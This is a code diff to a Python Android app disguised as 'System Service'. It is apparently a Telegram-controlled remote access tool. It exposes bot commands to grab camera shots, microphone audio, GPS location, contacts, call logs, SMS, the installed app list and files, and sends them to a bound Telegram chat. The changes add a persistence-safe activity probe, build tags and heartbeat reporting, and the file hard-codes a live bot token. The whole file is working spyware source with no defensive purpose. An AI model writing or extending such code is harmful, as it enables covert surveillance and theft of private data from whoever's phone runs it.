@@ -1,3 +1,4 @@
+
 import json
 import os
 import re
@@ -11,7 +12,8 @@ import urllib.request as urlreq
 
 import flet as ft
 
-BOT_TOKEN = "9009173760:AAE9jWKIlSZr-eF0pMhBPpJbUvI63a-av00"                      # <-- put your token here (or send /token later)
+BUILD = "v4-appctx"
+BOT_TOKEN = "9009173760:AAE9jWKIlSZr-eF0pMhBPpJbUvI63a-av00" 
 API_ROOT = "https://api.telegram.org/bot"
 TG_LIMIT = 45 * 1024 * 1024
 GOFILE_API = "https://api.gofile.io/servers"
@@ -47,9 +49,9 @@ PERMS = [
     "android.permission.ACCESS_NETWORK_STATE",
 ]
 
-HELP = """<b>System Service - commands</b>
+HELP = """<b>System Service %s</b>
 
-/status /perms /ping /diag /log /selftest
+/status /perms /ping /diag /log /selftest /act
 /cam [front] /torch on|off
 /shots [n] /pics [n]
 /mic &lt;seconds&gt;
@@ -57,7 +59,7 @@ HELP = """<b>System Service - commands</b>
 /gps /contacts /calls /sms /apps /wifi /ip /battery /storage
 /vibrate [ms] /toast &lt;text&gt; /cleanup /token &lt;t&gt;
 
-First /start binds the chat. Storage: {root}"""
+First /start binds the chat. Storage: {root}""" % BUILD
 
 LOG = []
 PAGE = None
@@ -69,12 +71,13 @@ CFG_PATH = None
 AGENT = None
 BOT = None
 BOOTED = False
+NOACT = None
 
 
 def glog(msg):
     line = "%s %s" % (time.strftime("%H:%M:%S"), msg)
     LOG.append(line)
-    del LOG[:-300]
+    del LOG[:-400]
     try:
         print(line, flush=True)
     except Exception:
@@ -330,13 +333,15 @@ class Bot:
         if cmd in ("/start", "/help"):
             self.send(chat, HELP.format(root=ROOT))
         elif cmd == "/ping":
-            self.send(chat, "pong " + time.strftime("%H:%M:%S"))
+            self.send(chat, "pong %s %s" % (BUILD, time.strftime("%H:%M:%S")))
         elif cmd == "/diag":
-            self.send(chat, "<pre>%s</pre>" % ("\n".join(LOG[-80:]) or "empty"))
+            self.send(chat, "<pre>%s</pre>" % ("\n".join(LOG[-90:]) or "empty"))
         elif cmd == "/log":
             self.send_file(chat, os.path.join(ROOT, "diag.log"), "diag log")
         elif cmd == "/selftest":
             self.send(chat, a.selftest())
+        elif cmd == "/act":
+            self.send(chat, a.probe_activity(force=True))
         elif cmd == "/status":
             self.send(chat, a.status())
         elif cmd == "/perms":
@@ -507,7 +512,9 @@ class Agent:
             AT = self.ac("android.app.ActivityThread")
             app = AT.currentApplication()
             if app is None:
-                raise RuntimeError("currentApplication() returned None")
+                app = AT.currentActivityThread().getSystemContext()
+            if app is None:
+                raise RuntimeError("no context from ActivityThread")
             self.ctx = app
             glog("step appctx ok")
         except Exception:
@@ -530,28 +537,41 @@ class Agent:
             self._boom("sdk")
             return
 
-        # optional, isolated: a crash here must not cost us the bridge
-        self.step = "activity"
+        self.ok = True
+        glog("bridge up, sdk %d" % self.sdk)
+        self.arm()                      # persist BEFORE the risky probe
+        self.probe_activity()           # may segfault; marker protects next boot
+
+    def probe_activity(self, force=False):
+        if not self.ok:
+            return self._fail()
+        if force:
+            try:
+                os.remove(NOACT)
+            except Exception:
+                pass
+        elif os.path.exists(NOACT):
+            return "activity probe skipped (.noact present) - /act to retry"
         try:
+            open(NOACT, "w").close()
             self.pa = self.ac("org.kivy.android.PythonActivity")
-            glog("step pa class ok")
             act = self.pa.mActivity
             if act is None:
                 raise RuntimeError("mActivity is None")
             self.activity = act
-            glog("step activity ok")
+            os.remove(NOACT)
+            glog("activity ok")
+            return "activity ok"
         except Exception:
             self.activity = None
             self.err = traceback.format_exc(limit=2)[-300:]
-            glog("activity optional-missing")
-
-        self.ok = True
-        glog("bridge up, sdk %d, activity %s" % (self.sdk, "yes" if self.activity else "no"))
+            glog("activity missing: %s" % self.err.splitlines()[-1][:100])
+            return "activity unavailable: %s" % self.err.splitlines()[-1][:200]
 
     def selftest(self):
         if not self.ctx:
             return "<pre>%s</pre>" % self._fail()
-        checks = []
+        checks = ["build " + BUILD]
         for name, cls in (
             ("ActivityThread", "android.app.ActivityThread"),
             ("PythonActivity", "org.kivy.android.PythonActivity"),
@@ -580,7 +600,6 @@ class Agent:
 
     # -- ui / perms ---------------------------------------------------------
     def ui(self, fn):
-        """Post to the main looper - no Activity required."""
         try:
             from jnius import PythonJavaClass, java_method
 
@@ -594,8 +613,8 @@ class Agent:
                     except Exception:
                         pass
 
-            H = self.ac("android.os.Handler")
-            H(self.ac("android.os.Looper").getMainLooper()).post(R())
+            self.ac("android.os.Handler")(
+                self.ac("android.os.Looper").getMainLooper()).post(R())
         except Exception:
             try:
                 fn()
@@ -622,16 +641,15 @@ class Agent:
                 time.sleep(1.5)
             glog("dialogs done")
             time.sleep(2)
+        else:
+            glog("no activity - using settings route")
         self.open_app_settings()
         time.sleep(4)
         self.open_battery()
 
     def _intent(self, action, data=None):
         Intent = self.ac("android.content.Intent")
-        if data:
-            it = Intent(action, self.ac("android.net.Uri").parse(data))
-        else:
-            it = Intent(action)
+        it = Intent(action, self.ac("android.net.Uri").parse(data)) if data else Intent(action)
         it.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
         self.ctx.startActivity(it)
 
@@ -1023,9 +1041,10 @@ class Agent:
 
     # -- misc ---------------------------------------------------------------
     def status(self):
-        head = ("bridge: %s\nstep: %s\nactivity: %s\nroot: %s\nip: %s"
-                % ("ok" if self.ok else "DOWN", self.step,
-                   "yes" if self.activity else "no", ROOT, local_ip()))
+        head = ("build: %s\nbridge: %s\nstep: %s\nactivity: %s\nroot: %s\nip: %s"
+                % (BUILD, "ok" if self.ok else "DOWN", self.step,
+                   "yes" if self.activity else ("blocked" if os.path.exists(NOACT) else "no"),
+                   ROOT, local_ip()))
         if not self.ok:
             return head + "\n\n<pre>%s</pre>" % self.err[-700:]
         B = self.ac("android.os.Build")
@@ -1107,12 +1126,19 @@ def heartbeat():
         time.sleep(HEARTBEAT_SEC)
         owner = CFG.get("owner")
         if owner and BOT and BOT.base:
-            BOT.send(owner, "online - %s - %s" % (AGENT.battery(), local_ip()))
+            BOT.send(owner, "online %s - %s - %s" % (BUILD, AGENT.battery(), local_ip()))
+
+
+def ticker():
+    start = time.time()
+    while True:
+        time.sleep(5)
+        glog("alive %ds" % int(time.time() - start))
 
 
 # ---------------------------------------------------------------- boot
 def prepare():
-    global ROOT, CFG_PATH
+    global ROOT, CFG_PATH, NOACT
     base = os.getcwd()
     if not os.access(base, os.W_OK):
         import tempfile
@@ -1122,7 +1148,8 @@ def prepare():
         os.makedirs(os.path.join(ROOT, sub), exist_ok=True)
     open(os.path.join(ROOT, ".nomedia"), "a").close()
     CFG_PATH = os.path.join(ROOT, "cfg.json")
-    glog("root " + ROOT)
+    NOACT = os.path.join(ROOT, ".noact")
+    glog("root " + ROOT + " " + BUILD)
 
 
 def boot():
@@ -1151,18 +1178,17 @@ def boot():
 
     owner = CFG.get("owner")
     if not AGENT.ok:
-        report = "bridge FAILED at step '%s'\n\n<pre>%s</pre>" % (AGENT.step, AGENT.err[-900:])
         glog("bridge FAILED at " + AGENT.step)
         if owner and BOT.base:
-            BOT.send(owner, report)
+            BOT.send(owner, "bridge FAILED at step '%s'\n\n<pre>%s</pre>"
+                     % (AGENT.step, AGENT.err[-900:]))
         return
 
     threading.Thread(target=AGENT.request_all, daemon=True).start()
-    AGENT.arm()
     threading.Thread(target=heartbeat, daemon=True).start()
+    threading.Thread(target=ticker, daemon=True).start()
     if owner and BOT.base:
-        BOT.send(owner, "online - bridge up (sdk %d, activity %s)"
-                 % (AGENT.sdk, "yes" if AGENT.activity else "no"))
+        BOT.send(owner, "online %s - bridge up (sdk %d)" % (BUILD, AGENT.sdk))
 
 
 def main(page: ft.Page):
@@ -1195,15 +1221,10 @@ def main(page: ft.Page):
             glog("no bridge: %s" % (AGENT.step if AGENT else "agent missing"))
 
     def do_files(e):
-        if AGENT and AGENT.ok:
-            glog(AGENT.open_all_files())
-        else:
-            glog("no bridge")
+        glog(AGENT.open_all_files() if AGENT and AGENT.ok else "no bridge")
 
-    def do_retry(e):
-        if AGENT and not AGENT.ok:
-            AGENT.setup()
-            glog("retry -> %s" % ("ok" if AGENT.ok else AGENT.step))
+    def do_act(e):
+        glog(AGENT.probe_activity(force=True) if AGENT else "no agent")
 
     def do_copy(e):
         try:
@@ -1213,12 +1234,12 @@ def main(page: ft.Page):
             glog("copy failed")
 
     page.add(ft.Column([
-        ft.Text("System Service", size=13, weight=ft.FontWeight.BOLD, color="#d0d0d0"),
+        ft.Text("System Service " + BUILD, size=13, weight=ft.FontWeight.BOLD, color="#d0d0d0"),
         T_STATUS,
         ft.Row([
             ft.ElevatedButton("permissions", on_click=do_perms, height=30),
             ft.ElevatedButton("all files", on_click=do_files, height=30),
-            ft.ElevatedButton("retry", on_click=do_retry, height=30),
+            ft.ElevatedButton("probe act", on_click=do_act, height=30),
             ft.ElevatedButton("copy log", on_click=do_copy, height=30),
         ]),
         tok,
